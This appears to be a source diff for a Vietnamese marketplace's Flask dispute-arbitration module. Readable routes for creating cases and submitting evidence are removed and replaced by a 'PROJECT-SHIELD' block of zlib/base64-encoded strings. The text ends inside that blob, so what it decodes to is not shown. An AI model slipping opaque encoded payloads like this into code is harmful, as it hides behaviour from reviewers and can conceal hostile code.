-    case_dict["order_info"] = order_info
-    case_dict["sqlite_verification_checks"] = [
-        {"check": "Phong tỏa dòng tiền Quỹ Đảm Bảo Escrow", "value": f"{int(float(case_dict.get('amount') or 0)):,} ₫ (Đơn #NVD-{oid})", "passed": True},
-        {"check": "Đối chiếu Lịch sử Chính sách & Bảo hành (SQLite)", "value": f"Đã kiểm tra {policy_logs_cnt} bản ghi lưu vết bất biến", "passed": True},
-        {"check": "Xác thực Mã vận đơn & Lộ trình NVIDIA XPRESS", "value": f"Mã vận đơn: NVX-{oid:04d} ({order_info.get('status', 'shipping').upper()})", "passed": True},
-        {"check": "Áp dụng Quy trình Chuẩn Doanh nghiệp (SOP)", "value": f"[{sop_c}] {ENTERPRISE_SOP_WORKFLOWS[sop_c]['name']}", "passed": True}
-    ]
-    return jsonify({"ok": True, "case": case_dict, "sop_catalog": ENTERPRISE_SOP_WORKFLOWS}), 200
-
-
-@bp.route("/court/create", methods=["POST"])
-def create_new_arbitration_case():
-    ensure_admin_dispute_tables()
-    data = request.get_json(silent=True) or {}
-    order_id = int(data.get("order_id") or 1)
-    sop_code = (data.get("sop_code") or "SOP-01").strip().upper()
-    if sop_code not in ENTERPRISE_SOP_WORKFLOWS:
-        sop_code = "SOP-01"
-    sop_meta = ENTERPRISE_SOP_WORKFLOWS[sop_code]
-
-    buyer_name = (data.get("buyer_name") or "Nguyễn Văn Khách").strip()
-    seller_name = (data.get("seller_name") or "ASUS ROG Official Mall").strip()
-    reason = (data.get("reason") or f"{sop_code}: {sop_meta['name']}").strip()
-    description = (data.get("description") or "Yêu cầu Hội đồng Trọng tài đối chiếu quy trình SOP và bảo vệ quyền lợi Escrow.").strip()
-    buyer_ev = (data.get("buyer_evidence") or "Video mở hộp đồng kiểm & Hình ảnh chụp thực tế.").strip()
-    amount = float(data.get("amount") or 1890000)
-
-    conn = get_db()
-    cursor = conn.cursor()
-    cursor.execute("SELECT customer_name, COALESCE(total_amount, 0) FROM orders WHERE id = ?", (order_id,))
-    ord_row = cursor.fetchone()
-    if ord_row:
-        if ord_row[0] and buyer_name == "Nguyễn Văn Khách":
-            buyer_name = ord_row[0]
-        if float(ord_row[1] or 0) > 0 and not data.get("amount"):
-            amount = float(ord_row[1])
-
-    cursor.execute(
-        """
-        INSERT INTO disputes (
-            order_id, buyer_name, seller_name, reason, description,
-            buyer_evidence, amount, sop_code, workflow_step, status, sla_deadline
-        ) VALUES (?, ?, ?, ?, ?, ?, ?, ?, 2, 'pending', ?)
-        """,
-        (order_id, buyer_name, seller_name, reason, description, buyer_ev, amount, sop_code, f"Cam kết xử lý trong {sop_meta['sla_hours']} giờ")
-    )
-    new_id = cursor.lastrowid
-    case_code = f"ARB-2026-{new_id:04d}"
-    cursor.execute("UPDATE disputes SET case_code = ? WHERE id = ?", (case_code, new_id))
-
-    cursor.execute("SELECT * FROM disputes WHERE id = ?", (new_id,))
-    new_disp = dict(cursor.fetchone())
-    _ensure_dispute_timeline_initialized(cursor, new_disp)
-    _notify_dispute_parties(
-        cursor,
-        new_disp,
-        f"⚖️ Khởi tạo Hồ sơ Phân xử #{case_code} (Đơn #NVD-{order_id})",
-        f"Đã kích hoạt quy trình [{sop_code}] & phong tỏa tạm giữ {int(amount):,} ₫ trong Quỹ Escrow."
-    )
-    conn.commit()
-    conn.close()
-    return jsonify({
-        "ok": True,
-        "dispute_id": new_id,
-        "case_code": case_code,
-        "message": f"⚖️ Đã khởi tạo hồ sơ phân xử #{case_code} theo quy trình [{sop_code}] và thông báo cho các bên!"
-    }), 201
-
-
-@bp.route("/court/case/<int:dispute_id>/evidence", methods=["POST"])
-def submit_arbitration_party_evidence(dispute_id):
-    ensure_admin_dispute_tables()
-    data = request.get_json(silent=True) or {}
-    actor_role = (data.get("actor_role") or "BUYER").strip().upper()
-    actor_name = (data.get("actor_name") or "").strip()
-    message = (data.get("message") or "").strip()
-    new_sop = (data.get("sop_code") or "").strip().upper()
-
-    if not message and not new_sop:
-        return jsonify({"error": "Vui lòng nhập nội dung đối chất hoặc bằng chứng!"}), 400
-
-    conn = get_db()
-    cursor = conn.cursor()
-    cursor.execute("SELECT * FROM disputes WHERE id = ?", (dispute_id,))
-    row = cursor.fetchone()
-    if not row:
-        conn.close()
-        return jsonify({"error": "Không tìm thấy hồ sơ!"}), 404
-    disp = dict(row)
-
-    if not actor_name:
-        if actor_role == "BUYER":
-            actor_name = f"👤 {disp.get('buyer_name') or 'Người Mua'}"
-        elif actor_role == "SELLER":
-            actor_name = f"🏪 {disp.get('seller_name') or 'Gian Hàng'}"
-        else:
-            actor_name = "👑 Trọng Tài Viên (Admin)"
-
-    if new_sop and new_sop in ENTERPRISE_SOP_WORKFLOWS:
-        cursor.execute("UPDATE disputes SET sop_code = ? WHERE id = ?", (new_sop, dispute_id))
-        sop_meta = ENTERPRISE_SOP_WORKFLOWS[new_sop]
-        cursor.execute(
-            """
-            INSERT INTO dispute_timeline_logs (dispute_id, actor_role, actor_name, action_title, content, sop_step)
-            VALUES (?, 'ADMIN_JUDGE', ?, ?, ?, 2)
-            """,
-            (dispute_id, actor_name, f"Cập nhật Quy trình Áp dụng sang [{new_sop}]", f"Áp dụng: {sop_meta['name']} (Tham chiếu {sop_meta['legal_ref']}).")
-        )
-
-    if message:
-        if actor_role == "BUYER":
-            cursor.execute("UPDATE disputes SET buyer_evidence = ? WHERE id = ?", (message, dispute_id))
-            title_str = "Người mua bổ sung chứng cứ / Lời khai đối chất"
-        elif actor_role == "SELLER":
-            cursor.execute("UPDATE disputes SET seller_response = ?, seller_evidence = ? WHERE id = ?", (message, message, dispute_id))
-            title_str = "Gian hàng gửi phản hồi đối chất & Bằng chứng kho vận"
-        else:
-            cursor.execute("UPDATE disputes SET admin_note = ? WHERE id = ?", (message, dispute_id))
-            title_str = "Yêu cầu xác minh từ Hội đồng Trọng tài Sàn"
-
-        cursor.execute(
-            """
-            INSERT INTO dispute_timeline_logs (dispute_id, actor_role, actor_name, action_title, content, sop_step)
-            VALUES (?, ?, ?, ?, ?, 2)
-            """,
-            (dispute_id, actor_role, actor_name, title_str, message)
-        )
-        _notify_dispute_parties(
-            cursor,
-            disp,
-            f"💬 Cập nhật đối chất mới tại Hồ sơ #ARB-{dispute_id:04d}",
-            f"{actor_name}: {message[:100]}"
-        )
-
-    conn.commit()
-    conn.close()
-    return jsonify({
-        "ok": True,
-        "dispute_id": dispute_id,
-        "message": "✅ Đã ghi nhận bằng chứng vào Dòng thời gian Đối chất 3 bên & phát thông báo!"
-    }), 200
-
+# NIVIDA-FULL-PROJECT-SHIELD-V66: PROTECTED PYTHON MODULE
+import zlib as _z, base64 as _b
+
+_SHIELD_MATRIX = (
+    '<_YD13Dk$y(^N{@C5p1;*rHK|e3G?jdn!vINg<etj8B@@6+=9;z(rQGlHNEEYm%#k{tFOUPp5pDW',
+    'c4Dwfz$yZ`~@Xuq3J#BMSC$0e%)9AMGw;yfPAl;7w8J@+J6i|`|GtS&W2wQQFzN<p;ptt#0>k}>p',
+    'DtlFxY2>_MG+ztntGtE1{j=1*VhcgEiyxiZ&Ox;YI2&B#!fgk|mP3#C#^fwa1t6+Dl2`s|bA(Qb?',
+    'o~g-+cmH*efE$Vf6E@zn$V>$LnCG9uZAHMC=~awK|oKJ&f?*4z@l0?WD5dD-!Tne86<zm^MMtAA%',
+    '5OXyrR_<-+<H#6@RVmq@%m3CuA`%WH<zmn<?Q-Bg!nb|WM#g*s8$<W?cnXi^}1dQQ8oUQ@5mOJmd',
+    '3zg0OSdKl~5g3EZ^iNydZ=YuC^VY$h?Xb%}qbgZc!;jE3Y=*E?YaYJRaI;)oKeC6zX=3{Y0SfqVk',
+    'jj{S3dd;=Z0tdGCWPKG+_B4-{I*6?#TMY6_EW2<^nQj=FJi-l_TZFv`Lf~$F8X8U5Z;Gy{_9Yljf',
+    'oY9Wl_j)L9uON-ar-UAy@CZx4{5v@nJA5#cjf)b3jKxXXEKEwf6T#u|WZ+;WkvwVOS|THTELo<f&',
+    '7Qbk=FCfJ~#tVfz6pt+|<eFVmjL6{Y+HvmXA{sL?s?)xif5-?A_cy2@trHstd<yQ`WyyCjIH)E>5',
+    'r*a^eiGngX#fI)l4F+^>G7|ytdX*3PPw%W5M;Md=jN=Y%ls@L9Xt!Et`!Tx7|16@Uz4Pq~rRw14K',
+    'FI${l^Do9gb}+UJLVN?d?S?8>KKNOB+XcVdrN{&&n4=rC6>#VU38<fzV;c;vVjSc@&?xjO`6q4L#',
+    'QeKV3qI6`bTu{{L<SUOqi3{4l>`5xIodmDmC=yt_|lbLV+2=c{@5)+S?4W)khF=U<;CbY?$v&$&d',
+    '`$T97~N#JWc0BtE6X12OQ+;o%mYeqhS96!DiuCImG>{$}$L*4Lse|i=+cuFd=25JrJ*^7E3*^M@r',
+    'O@LB_AW-&~)*gpeY=y8)1TDG?myWkp{nmDtu*m7=2qx$)RCy0r=N9Gzt=4kC$!GxncIIqbo`vpCU',
+    'd(7{{>B0J{MTzPYR$W1MB=`Ssa<p0NlJ=(JHn$x=i)?S4@a&<uy2;;V;8t^kRb-=^v0|?7a;4$|<',
+    'yA>OjE$HM^{-*95SFZ0HQgJ!CIbujwb;+8DSddj33A_JhO2~I0SftCl#dv_$qKM^ZHbu*7>Fs*$m',
+    '7Jl%1Ih4NE(8EvQ+IHo5*FpOKL;b!Fm{GJxxnu-KVYL=X2Odd@pU6{iPdQ%x$Xxo)6ePfeH?v%iI',
+    'd(godt!K3c0^}*~amwGWC3At)NUokd0Y>4W!$C31-oYudaVw?1%TlnTcI|g*E~VAYa4zgQv@q=dy',
+    'e2*c?mBZE}V*RSu?+m@yt6Ty_{qfaqT6fPDhvpaAK;?W`>>PP35geZe1OL@|<MAKy<_A(#Of&6NF',
+    '84!|is6o<@}m5N^Ku|hut?EzBYm`ZS#b~cNTCs|3P){wwFq9@LK=AS${<;KHgE2F#b0XxwCboM^#',
+    '*ip`e%BLsSRLY^o3e-cVY!yP~W#E|ZuSh1;LJsaH_oSaI#o0EeW_%^3BS|%l@Ozb`;*s6INqbA7K',
+    '$_%R6K_fmol}cPWj}&L5N!p%lxp!7<q(sL#3Vo85Rw>kHOJf|x&6|*)8wA6kE|yk%glTdPBjXrf$',
+    'AwDx3U_Dh96{waoC*U|1*x>t1O!mL<*-H)6e}qI((0sz3Lez{(oNFb}7tmbEXeJfPlW-mEKO=pe8',
+    'O(z({haTE*VFk#4*-SzSzHNBxSuHyKV%I#EjQZW`38&G5YV@tQvB0lE)xXiL&n{X3nt@$_%1(1E^',
+    'z(})Aw;#tY~C6Tz7Y@%6jmy2#~&RL>_x8g*GB|LiQ>OgW{R3Vd~*vrR&&hI!1jnZKc6NHCe{Wneq',
+    'tV?$TpuSx_fcxp1w`GFvfn^l0yNa^{DTEj$8L}3>C!#Yi-=y7_--YpD1p<D3B{WZB7JR&iO<}isR',
+    'N7>S35T>rXF7MhsrT?`oiIP~c#rtlo(R)CSR{%$MfM%Dokj~xn98Fb6HJMWSFVoJVdQZ<WgZIK5O',
+    'PH=Vu!8pjUVbEHcefwW=8&I`O^Lz;sk|U9{H^`@eQgHrs_}O1eBA|;ON8DeV(Gc=K@Ph{hJi0MpE',
+    '-$FrY;r@GjaBIQ~>SSyjXMqTTx;67Kf}&0MN&X5vdW2eOdg>H?-85<-#QlWJ!H+U_Ak@ru{mS6<>',
+    'gGkfO2?cu$)l2`O{dVW%@Hzl3rFZ(H@WAIjx?tn7PY&H@1iy#74^Tg=Y(EKqfKV-W+$$N%zckgab',
+    '!4X?Bjks;<MiNRV+pdE0`N(NVaJ6nS@gq0~b6sg28%WSjLh%g+%SchAvaFrQ@}ugSB1Fc=!QNRy0',
+    '}(q=FhUeAan@))88BF&Ie2efDy2t56RUacp`*2-^PPebcEX36eu5d(0i00H553o_T@8ZoJO~FMnx',
+    '{K0W-({M95rEo*%^~Z+pj(A@|z9x5uLch9<*x>&KA7mWc5?=Fin}-)+F#A03=5*CEc*HP?4c)4JE',
+    'aWceZSG&~s;6BJDE!1hHWlY}xbAntXJe-C|@z7Cfm_2ZD79Z_g!PA;TVZkmhYjfsS~}ok4T(lbiE',
+    '`ua!iB#4I0S*Baq-io?#OP{NZt5W07<^eg0!O<c}FtQSAqZA;M!Axb;x>-!AqYSwSfsZ~>wezKVs',
+    '%)z3YZ@Uc~5Md2DJE~NJl|>W{N3rY#FDe8TqT3a=(KUg78{tQH;LB(R$eN{d=W*4^g0&#&Bquu{P',
+    'VKI#O-KJz#aYEuV5D>Lv5iAl#=2RI6}a3ZZE<&hO5PkgS+Ug*?dD$O^>+3WF~bbiV}j{xdq>T4%-',
+    'V^f{pB2o9&KLe#y+O?&MKma6mt@7j3UYwn0-?ryXS-|o3`4=qy=2~icWC-(2E$+9oVMqc{EKWywD',
+    '&g>27vI3=ZnNPol7HpULpUqX3ERnysu5AygkFKGY3EWuPKGE7KFO&$d~#I|fM)N(`dS?V?x9UeCs',
+    'r92Paq51hnXW7u##)gXQZwoxb-JUtGwqXHqmrGBck+BOD#^j!I-->OGVe*}`b*uRV$ZaeSJKFoEr',
+    '@fZF+e!!Y&d2p1>qLGc>F-=%9k*l>v;cQ^+Cq*syDqMs9Ad*VvwuFA;GW6;67_i=#@vB}8c~tXvg',
+    'I$-s{i&doEE?N>%0-8v?xTQ|;95?uQ9YU=1H>wA+Z{t@a)hHA>OGB6I{IEL^X}S-R4ek2AjTU>Z5',
+    ')V=uO)4dKL)T<NRnz}Ru@h>mC6MKH6{ZcnIr%VPfWfq<qh%UVyZcG-etHKInkpK7BlTm^40yqu(C',
+    '`!=*-AO&{k+mxXxh-2UoKG;~F7NBhLDf^gFy4S`n7`@zJ1z1q8Fo#6XI5E$=1l!btV~SgYS!<m5M',
+    '@GgWPI`75w6nKy}@bhbN`OPQ&647H-Mjb^Z8Lcfh9qe(#zA6k1dXInn)(U(m5#`z4xi|KKZ6<XCi',
+    'H;rfcL-}UZJ(Uu00FI7vaRb^JW)roS?OjC5D5Vn2dwITl(R-G+I+a&0$2C3mVOSql`)(g6gPd<4s',
+    '!3?+dC~Y!K|1(lFXGgnwA!}@svqo)t*j>uyi6%_OR3jEjpYzBnu3$EI{lK5C)1-3TVeWVXeT!0-A',
+    '@D81#m87U=Qlh+r)|d`#l-7K%63z<k>}4nwQd_p#cu$LOy-Vha#gsi`@+Z4<%<O^nUkL#s(R|5zu',
+    'De`jSU)cb(&!<E1d7pDHjeJk20&;nL8<sDBQ-b9DmHD^X0ucet#=r)N{;PU(vW1s9GuxQ?v<SG+k',
+    '&d#zt;=(eB%FJhkmgZC2nO7^O-Od{C(qlHLR`jmKjMd)e9^VAr}j&KO|h+&d9kuRr3VlEumrc?h#',
+    '$e6GaORZzy(MiUy7%^(?LTj~eb-o2C5w*MBI%CeHp=QHF#me@<{mSKynWYMI$y(wH=AQ9UH2*FJj',
+    '~qT!94^=e>jOT-p*G2{tXqw9F@DbvAyd|qh}s3RhWM@v-}A{6m*OuFE$!H|$p&)(b}PSOMQFP20%',
+    '4(6pRm5&*b@?*HoFt5z;ZRCLL{n<=-uMCe;(5r4}hVnRZh_~qbT14mraqXBaNbrH%VDa`hl5hi0X',
+    'LhYZ~`ilbvNNdH`EFL3XbdQzM$T>{F6%GJN_3<1F_D_%SP<wcf3MXyD_<>0I{+lSc;5;qaobU~Y4',
+    '*P&P>b*Gyypx9qvbV^yPd64KM>Aci}TTZJ?@zL+q8mA}ks7rU>M;7>U*`>(RIF!qBu+LI%fvyF~?',
+    ';CxJ*LEMzQ)Mk8b!hX0ho)ta{L@}+hvN+EpSADqyubh!v!`@NyP{&90?R~>fIT#J6!Lt!NZH>BI%',
+    '%}`e%(r@4S!1uvv2j!8vk<E5?(2lYU2BJKy2j#6*otxY1u>4GLA?bxa1yL=<~a>)w_j|;r22GF_l',
+    'F_EsrOo}&PUfqH3=KNfnb^Fs@f_{RQ+?3GotWBH@H#yHPO1z7z!4bb7=zR3VY7rNK`swz~aR0l^6',
+    'k4*fFp2pAhg6b1jVw%%1sq$^D44ix=Pe=iJiZ`Q&xBZ3K{Ln7pek&=x2w5&1F40r}Z?%@yq>T<0R',
+    '8FuqKcp4_&HoaTihZ$%QM>zR5uE^!Y&Jf7|lXlVscqy+krFe=X|*-PCKY*iLuKiI+9Jvhet#>uXt',
+    'jc&hxZ+h3<h?TYfNWK`Cp2tG>b*+f%nln^Qr%B$@A1*5e%5C9iUk<^zAq3VBQ-(xR)-E%3WxrQSB',
+    'qm<6fwa>CpN`GRn#5AT5*L562wAlN(Wfa*lb1t5=M#%}W_$Bn98I;L@k#Il4EE$WnjdX=JNpRd)Q',
+    'Q5T@zzl+t=eUA-A>Jz7gnopcDE_W0?SnS^Ol*d1TQgHx{dH$sCRZ7WP502b)+W=b$98?P4zn{z-r',
+    'pZim)eY!=|IKV4YIt{k<j^{_-LZK<(VyoLVzXS!+4eS8J^V2PqOok>1%T3tMmAlGJZ=BkTHs?<oK',
+    'SBwWS}&HE^&W`-nl?MK|M<H<vqPZB}QaWn7ZsmdS#Vp^o!ogR(T)|&K|Om)J1fg=H@5_@jSy;}lc',
+    '6v_CCy0O=3E(=wkk$BteBz^;HuHwTh-{{l&hE&kx#^(UGl!N+tcQlgn7AQFSvYfUmYikLp-w`H3^',
+    'f&pYm3EoH0|YqdpD?N#5P#Rhl@N{zKK9WAd3?O70v>m|q^Qp<&y@c?y-!+MQhx_&$vv@j;Z<P{dJ',
+    'k?<ND@X~$uUo9OrXzR<a`?VPt-}?oSMaGrk&@Ix&3S6zQu5SZV9fE5bkVhNqdLV+QJ3w4tNJ{oLd',
+    '=4T6KZb@O>!-T8KZeZi62Vy{AToH*j(kCsRIRrE;<YJQ)o$ykot_NN6zS+c@{-%r8YCDBU4~ebu*',
+    'Vb4tYU?`h=PWKc3p6<LnW8Kro0xPsYoTx2vM>e2u!Hk&h<VckD)5gb=|&DNJU+5X$GRib>VH^?dG',
+    'E_oZ<<EO)bNgv3xR;ksFon;p|=q^a~7BlvF0rF(?pBcwBOq}?q#s%rPYCtNX194r#Ucq$ug7fwOL',
+    '!_pHB2z5brqYgDs{;>q`B)?Unga_@baA;%BwualkQ3y1St(H%jW?#nFbQF|63`cLe&|yM&P$zN1K',
+    'f%28t@>eQD1~mcj#07D@955?6>k1oX%ifcq`q6JyD#8M3OH0u}8Qgi%gQVt?yY7Y)~F`6E*Cgv@b',
+    'Kw=cmHLULfqeU17?W=C7D>El%Zx6m+B2W=ihO1wW{{Bg<zb`99-fCei;3U|jVf2-N8&?V>^(C=K?',
+    ';7#sO#D6^riX;D13Eue2HiA!J@^O1DvRMa@Gll#~tO@hJGv0UC$BwQBf_6MuD;y4c_i_a6|WHx&o',
+    'WR%kgRwCfZdzv(tLpYI59M*n|1yF#*%?0)owDeu9*iPM0U_xjsb$4#Alr61H_MP6HU;lx~x7&a{L',
+    'YMt=ZC#uYiv<O$)htdANU&pj6_kMrASeihvWX2;Jj8!q*=tGqIX_TU1YI>u7aYTQl>7CwyAece2|',
+    '$53K)Ew4Yjrg(lq5--$32Mt?RTjP8Yna6t~ww_f8GF*GONBAPokmfJYL{z3?Y<O*%4*q2dsMKnGv',
+    '9z?uY0JgpD0#LHDy&)^VU(w+b*ex}>gtvl{*^@$*VE4jUq&a?__ee!Ss>)t|U?bmr@cy5t3BSmxb',
+    '3ITP$@<8Kx0<sd2jB*?jDiJGeT4M84F#3B)0GoG?k4KQRXH2P~3*OQ_*=o;EU`+70gDKFmvJ!F+{',
+    '6i%ymy$wEg;wU$8{O{Bf1K>NM@a{j*MU|{zp^{5w&khfM$z_+)Z+CAz4`Q)3;G&!McF7jp@9Hl5W',
+    'kE#-crkNE*K>xH;FiDnU&H&sb8%&Qo=RB!RQn<;MVMkgkGS}Nuie9At#WCx^8vybg_2{T?%OQ)?g',
+    '9>6AU&;;W8b$N0mXbEcJ-yzpw#H<4#J_-8Ljp{%ae5b|DMUze0@1Ly;h-UIl|JU`3{{<^7!o9k8m',
+    'eK-yH3}p@iQzwSMpZ0dOUkt&x6j<m;M0mwKXbGw{|}uAc*A6;5F3BGt0{q+%O3m0<N-0!x1a(zTH',
+    'S#Fch0y!}J+1{YQO+`N|i;|x;lr?u;fdw4SpSgNwS0^o2j#P4CIE_W&g`OBct@~+-e{;dp2OGC<V',
+    'Dy^N|OY87zHJbp_UjFRA$f5Hj-GFz5U4d|dL!oC0jL%K)g?4Qa^_u>y$g;E>`eTRmk;I8)><h7xW',
+    '0RlOf9VO8;M}q<m-SQKf)Te8Itln*Jc0{aF?JeUP<h<{&S#QaOY*7lPs*~Kn%6sC(;iL*X(`Bbe1',
+    '1pR@z?9Gj4|WOG3B;Ta^#T`DKr9%4`;kZ9oKnKvRk)D_bbVw8E(2De;z;lEEG$#Zt?DVCBs$mc=E',
+    'g(2xS^r5J$+*`AJCsl7gm{-zCa6$tS{_>gIzjm-FU*%0M7Q{dB>D*5SR<UwY(4TalMtEyBf0V^M>',
+    'EC;c@|WW>FR?|U2onJr?lqhsavJNFXSQaUN$m1Bt=8C*wWK_M_kEZ<nDbQf;FJrSOZP$6m;x#4kW',
+    '**BfA*TW!hI*YFMf!tAkwB4gtXTulYL5}=@3oy$2&6PV|)b@qw5JwaP;;=Dy3={>5%}?<S-41Lg>',
+    '1W*3%KIiyfc1ORc~v0)i)#b9LB(i$pGw}Gib?=K?whY8JDoV`R=3yNYC?Lzf2M>SP!rMUwdzOIa6',
+    'WlVk>QG~Aa*p#AnP`0gdC^$!#Zim_ECuuE0JlgMd*sCJLLiwP67h8l($s1UH4zJi)<G~kY+HJ2N|',
+    'cR@x59J=W43HJ_vXGyoAI<I2Qf3NB>mc5J}0B%DAf#<2|<`J&Z^|miCFk30RHB)<X<c5!?SILpdi',
+    'd@E7r9h1~*q-xO!Biy^-zz=KM-EYntX3`$Fgi9MrxR>*k{s&Ns+97qG16}FS!dOK*8VxFP4Y*nJV',
+    'OYdJ=ZkmFz!v4_e)Ib~ZNQ^u5DtTKHX>3g*bqIq=X;ORvsMd=l4>*C96qpiH5qMGr2FV2DxbQBKq',
+    'fxFXpF&7bf82tXanlr!vwT2Sf?|E>-Z}6!8^dSci`8r2*gc^9iWYhLZkuyVd4?qZ;u+s1!+GfXGs',
+    '7G|RV7Kcw!Lbcb95G1blphqGa64;jb+ds<#uB<n*S?&XwV^g9i<miRRcPYs#`{A0=WApLAL6E&KC',
+    'SZV**26&vL#{q!E>xBM*`~w}Ha@?8W99D8P8!x)n7fv(_aDPZP%42EGqQ{4{Y3UL2B~MuhIj4<Dn',
+    'XNg?Vdbq;pAEMwc0_^sngJKFIj8o!(@CXoPa6a<ZLb+9)FaisWf6A|c|+8__~m$FZ?&w4zmv-|bu',
+    'I)0)+;^7m=E1Jc}W}S`wYF#yA_<o0Lp{C__Bfl2G#gH&5k%@lH=cWjB+-M~<oO?cn?L!BsJKe*pe',
+    '`>?kFk|4BJyDsCp>&Tdo%??;bPbg1g-QV~R1Rpd9KNW2<pYE79R>LvjL!#tm?!2DLG3+&KFjyJtn',
+    '-eNogJ>CS(CWaK{_%<s)1!M<jOCbn;j_i%wf9|HO-cXV5MNLdZp=Dz2@(+1cx;}JV(pMda7c;^7w',
+    '!Z5e+9x)2FMdVnH;|Gn~Q7f0ou$uIcfB(Fz5pGZ2VLwL@Zh$-~EG_A;7!N6AavNAd@!r1_M#d#p1',
+    ')${87lSKsY6$;v*%(m4Z+4+sY!FZnVg3+HrpMYQ%QNb|MnXa@{TlyTfNupf9z2Oe`NSIALnF5Ybl',
+    'pQe#p#i1y<kt_9|FYzXPLA-t2v|!WP%Lxmm?nB%)Ee#w5PH*v1)7CnRtq}A6^$p2^M=@6Xde-@pa',
+    'ikU+A)vy_Ekbag6TjJl)wps9dX8MxZ?t>INoAgyhi@!IG$eQAoqU>MOmO=Iz;M;j=O>6TeyrqKi*',
+    'yl)sLBfjG1O&Z+S~KCn73O*H#m*1tWbmmLbpqKkw|O)K0JTv47{P}kfnxwhBIPUxVD-((I5dPn{9',
+    'JXpS1yEl5oSKX*jmqcg`ZWAfq26LWjAr(1rDQf+P%-pOPu4L@W5=V9yT$t_08CPzmgdCB?NBPD=6',
+    'vo~~ye(@A<|)1zah4<RXSl>>Z-^Z9e*6$4!>vouiC)?)H_!nhTM6p1bK^-c2Agi}EXsCvDir$$B=',
+    'xvwp!p6FmTVe~lz^Mq2QcM8#?)3gz;D=T%pTk{5}9rXz<ZQNBW8k*TE8|Yz69c{gkL$knh1Bjy7=',
+    'K9uP{A_Gc`k$2{bgLWK1_vd=2jhRSa)Lo~N%<}O6E!O11B=~OQV;SQL|Vx9GfAx+dZK+pA1Yi|0+',
+    'CbXw01k199LCiL9p}|O*>;2RXVElqXai;kXJe5i<sWRzO$q(E@rQP23RVzT%!^S3C^Y(C~gUVpE_',
+    'a~K$@CVAeo_u35^+;M8|w=v<b>-=NDf?QR<5ENt9;#mGAXr{=S1#MDjXN{xy1eCABRtsXGgfhoyy',
+    'j-ibSzL-NQ*3;DJ9v~3hj)I3KJ&p6+w>Hq+*mi9GznF|uh0i1vQ9m25sy)T@Ng1g%!-lsUH7=cRi',
+    'CgS&dsc1)u0pG*1$Y#XPCH$BH*I8sV64brfFtbCwgpMT%WWm}OY%BoEsmv{KUhH@xWxxpw!bT{jY',
+    'Ab^=*)SiQrl*yKP;5`Qkxej`T!F5tOWX1UqAB4yCHdD#qF<i&E}_)kXD2$+D_fDVO1j<E(q762#v',
+    'W*j*+o|EoW8xbBk1W|Of!J=2@eS5Gv>Av4tB~tcA?5U^Iz<Q8BbkI<y_+GSI}=Lc|)we$!IoEOVE',
+    'DVEm$!=G{~V2bw~fn62v)%P5KcV%qN1;5x|uP-py~|DvIuZFYZ<3DoGjb0Lt<q5q;BiT!cR!Dl6z',
+    'Z6ePUH)*~~}g)`a$<PODA`f6UuH$YJTH)wrJ<h1WiyjO(y()tXkexVF-R8X_gK!M4n^(ls({Vu{L',
+    'tI7<Jb^+GQys)NanWh~g_H5R4PA%+G!>A(0PWF^AmK`M^N`NWA60MKDc{NJWv`{38eY1Zhn@Dyp|',
+    '2J)<v;+|)JTKp2_sYjk#uWC>yfikFA6&cS7il(Jbf4JXU)p%{9J}ukp+<qzztj~?Ut?kO#;ATAMS',
+    '~Gj6UsWesvem!S6xRl!TkBPD4NTep-<`S|7IrlhfYvq!?9h&z>b#Fg<;o;Arees0<{92rTQ5cksx',
+    'hB{!Uhh#<4x#^qCMKfZiw~J39(+Zu;O)SZSXr?lqGnvh1BNR06=cxW>Wq%+7&?lzPhK33Fem2@*x',
+    '*mhC;|YxOlIYdqC$&~I6eZw0C`BzCqr$bMl!Ic8@9watPJ!i%0HDWZGKBSfV#Q1=tsq`_aUs}F4!',
+    'rBFEj+8mTl!txdlAo*cv44+4pq1*`ePwk3tlBa+&jwF~$LA@=l^RL78u~ihSV+9bs$ffFt!?1T;y',
+    'gVVU;_2A)>v<^%^qcU=xb>UH^MA=LMRu<(Z=6t!$=2uU#+yICwhy@NHwz_bbi+z1V`m)q12#4F&~',
+    'T`yb|Py1QgneGmL)%zD9aqdxb<SfTX}UN-XA^lzEi#NTziusVh<Fp)&&;(Y&Ht&?I_wMf~yU`gA(',
+    'zjbQlEdU91`*;g?pnp?7bd+=;p;(%*@%+p<A1-C?G`M1|A$`bkawJfdq5uj4+bt<+-=bPJfz;+q<',
+    '2e+eq#R=suPTlT8c<GHJIwQ2V)n-E4&`&Z@7L&b)WuHO$wgO!wL7uq0sA#}QYQCw-ll{fr*S7<MC',
+    'Z=ZZe6~7FalQ_r0hc~;sH5YMbh4$I148=AO{DnjED0vZYj_InGfZ)k}=cUL5G_oc8Gb#M)Jn!k1Y',
+    'e>QEwtP?DCsn*xp<2ROgoXZN1NpACtF{3~Z#2D-H6SShS|AZ=^2!Wsq7$l3r~Q~W>feXm0BI7WY~',
+    '_BMWf5|392wvYS8Y|M?=RfQn+u=$673ghJGn`Ieal|c?+hN)&5f@|4>g|Q++LR*MrMxWGYVOJmIm',
+    'rNej@AC_dDntI^2z9b>Th1<z|$+Hn(P(=xk~!Ka-U_O3#{9KMUoSt><SR1vyMg?v>*PDdki`pM}!',
+    'WWWm4^@QGZx!8`M;i>l)1{H_RctZ_v+X;<j#?GH&^Tzdt{@Verw_BtI`^NC+#zeSd$q@X(hhbsH$',
+    'w}|4B;V^L}Qls{#TQ|PdQBzGO+u`n`7FU#pXXw+TYL6yB386a44(K<MNC-{zai4I!e3z9`Z!N0#9',
+    '}|733*bFO+-@)2=T0NesA$6%<B|+zs@1U~KNgyXj%jgpADV!M)NcX|@#Xc_+6T+F32<~Kk9^5&Y=',
+    '#==Q4Z81q1M{J>^p|$m_E>uaEqJ`UfDG{6UArkB+;|(oa(!DVXDC21hsgU42|W(++>~S=fe$a25>',
+    'xR*3Mb$Pm?qq?qB*bHGS!(Z{l}2J%mpeo3{)arkLcfu+{z5XK<Z)wa~my^GMGx0df1K-Ip(*i?_!',
+    'RG#LFoy4$I^tpBS$O^*t~HMM_?Y>rsZ&cQK+1iv8jwm9gfg+~%|=$<LB@&2fsWXqgbM;bJnM|1F9',
+    '^K~M=Nb%ltplEXU;jdA=hjnU9={tjgp-PWJ{CJ(DJjpGg-h7W1J|ajZ+A7WW6uI$Z&ZGezrp_gKI',
+    '#v}f5DbMswNeE390{Z-L4KD|d#XYEURcPST0!%}rMF6_b_?g(31hm;9J!YmmzK7)qI1G}2#>&!9B',
+    '7i1GAq+!W>fqu-3s^j($InHXL4`ox7XD|k@Pl}XyD~}1p<JCX;$KW_g)P|#f)=7@%wl=rh6jOr^J',
